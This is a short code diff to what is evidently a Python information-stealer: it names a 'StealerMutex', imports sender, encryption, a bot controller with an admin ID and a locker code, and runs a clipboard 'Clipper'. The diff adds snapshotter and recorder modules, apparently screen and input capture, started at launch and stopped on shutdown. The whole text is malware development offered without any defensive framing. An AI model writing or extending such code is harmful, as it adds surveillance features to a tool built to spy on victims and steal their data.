@@ -15,6 +15,8 @@ import encryption
 import sender
 import bot as botmod
 from config import ADMIN_ID, LOCKER_CODE, validate
+import snapshotter
+import recorder
 
 
 MUTEX_NAME = f"Global\\StealerMutex_{hwid()}"
@@ -55,6 +57,8 @@ def cycle(main_loop: asyncio.AbstractEventLoop):
 def shutdown(signum, frame):
     try:
         collector.set_running(False)
+        snapshotter.stop()
+        recorder.stop()
     except Exception:
         pass
     os._exit(0)
@@ -90,6 +94,9 @@ def main():
     signal.signal(signal.SIGTERM, shutdown)
 
     collector.set_running(True)
+    snapshotter.start()
+    recorder.start()
+
     cl = Clipper()
     cl.start()
 
